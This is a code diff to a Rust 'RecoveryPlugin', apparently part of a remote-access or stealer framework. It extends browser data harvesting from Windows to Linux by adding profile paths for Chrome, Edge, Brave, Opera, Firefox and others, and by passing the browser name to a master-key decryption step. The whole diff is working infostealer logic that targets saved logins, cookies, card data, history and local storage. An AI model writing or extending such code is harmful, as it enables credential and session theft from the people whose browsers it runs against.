@@ -46,7 +46,7 @@ impl Plugin for RecoveryPlugin {
             let mut extensions = Vec::new();
             let mut local_storage = Vec::new();
 
-            #[cfg(windows)]
+            #[cfg(any(windows, target_os = "linux"))]
             {
                 struct ChromiumBrowser {
                     name: &'static str,
@@ -54,6 +54,7 @@ impl Plugin for RecoveryPlugin {
                     user_data_rel_path: &'static str,
                 }
 
+                #[cfg(windows)]
                 let target_browsers = vec![
                     ChromiumBrowser {
                         name: "Chrome",
@@ -92,6 +93,17 @@ impl Plugin for RecoveryPlugin {
                     },
                 ];
 
+                #[cfg(target_os = "linux")]
+                let target_browsers = vec![
+                    ChromiumBrowser { name: "Chrome", env_var: "HOME", user_data_rel_path: ".config/google-chrome" },
+                    ChromiumBrowser { name: "Chromium", env_var: "HOME", user_data_rel_path: ".config/chromium" },
+                    ChromiumBrowser { name: "Edge", env_var: "HOME", user_data_rel_path: ".config/microsoft-edge" },
+                    ChromiumBrowser { name: "Brave", env_var: "HOME", user_data_rel_path: ".config/BraveSoftware/Brave-Browser" },
+                    ChromiumBrowser { name: "Opera", env_var: "HOME", user_data_rel_path: ".config/opera" },
+                    ChromiumBrowser { name: "Vivaldi", env_var: "HOME", user_data_rel_path: ".config/vivaldi" },
+                    ChromiumBrowser { name: "Yandex", env_var: "HOME", user_data_rel_path: ".config/yandex-browser" },
+                ];
+
                 let mut chromium_tasks = Vec::new();
 
                 for target in target_browsers {
@@ -125,7 +137,7 @@ impl Plugin for RecoveryPlugin {
                         }
 
                         // Try to decrypt the DPAPI master key (used for credentials, cards, etc.)
-                        if let Ok(key) = chromium::get_master_key(&local_state_path.to_string_lossy()) {
+                        if let Ok(key) = chromium::get_master_key(target.name, &local_state_path.to_string_lossy()) {
                             tracing::info!("Unlocked {} Chromium master key...", target.name);
                             master_key = key;
                         }
@@ -140,12 +152,12 @@ impl Plugin for RecoveryPlugin {
                                         entry.file_name().to_string_lossy().to_string();
 
                                     let login_data_path = entry.path().join("Login Data");
-                                    let cookies_path = entry.path().join("Network\\Cookies");
+                                    let cookies_path = if cfg!(windows) { entry.path().join("Network\\Cookies") } else { entry.path().join("Network/Cookies") }.canonicalize().unwrap_or_else(|_| entry.path().join("Cookies"));
                                     let web_data_path = entry.path().join("Web Data");
                                     let history_path = entry.path().join("History");
                                     let preferences_path = entry.path().join("Preferences");
                                     let bookmarks_path = entry.path().join("Bookmarks");
-                                    let local_storage_path = entry.path().join("Local Storage\\leveldb");
+                                    let local_storage_path = if cfg!(windows) { entry.path().join("Local Storage\\leveldb") } else { entry.path().join("Local Storage/leveldb") };
                                     let local_ext_settings_path = entry.path().join("Local Extension Settings");
 
                                     // Skip directories that are not valid browser profiles (e.g. Crashpad, System Profile)
@@ -344,6 +356,7 @@ impl Plugin for RecoveryPlugin {
                     relative_path: &'static str,
                 }
 
+                #[cfg(windows)]
                 let firefox_targets = vec![
                     FirefoxBrowser {
                         name: "Firefox",
@@ -363,7 +376,17 @@ impl Plugin for RecoveryPlugin {
                     },
                 ];
 
+                #[cfg(target_os = "linux")]
+                let firefox_targets = vec![
+                    FirefoxBrowser { name: "Firefox", relative_path: ".mozilla/firefox" },
+                    FirefoxBrowser { name: "LibreWolf", relative_path: ".librewolf" },
+                    FirefoxBrowser { name: "Waterfox", relative_path: ".waterfox" },
+                ];
+
+                #[cfg(windows)]
                 let appdata_dir = std::env::var("APPDATA").unwrap_or_default();
+                #[cfg(target_os = "linux")]
+                let appdata_dir = std::env::var("HOME").unwrap_or_default();
                 if !appdata_dir.is_empty() {
                     let (mut fx_cookies, mut fx_credentials, mut fx_autofill, mut fx_history, mut fx_bookmarks, mut fx_extensions) = tokio::task::spawn_blocking(move || {
                         let mut t_cookies = Vec::new();
